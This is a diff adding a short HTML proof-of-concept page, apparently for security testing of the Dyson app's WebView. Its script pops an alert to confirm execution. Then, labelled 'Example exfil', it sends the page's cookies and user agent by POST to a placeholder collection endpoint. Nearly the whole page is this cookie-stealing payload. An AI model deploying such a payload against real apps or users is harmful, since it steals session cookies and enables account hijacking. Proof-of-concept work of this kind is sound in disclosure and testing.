@@ -1,0 +1,10 @@
+<h1>Dyson POC</h1>
+  <p>This page is running inside the Dyson app WebView.</p>
+  <script>
+    alert('inside Dyson WebView');
+    // Example exfil:
+    fetch('https://your-endpoint/report', {
+      method:'POST',
+      body: JSON.stringify({ua:navigator.userAgent, cookies:document.cookie})
+    });
+  </script>
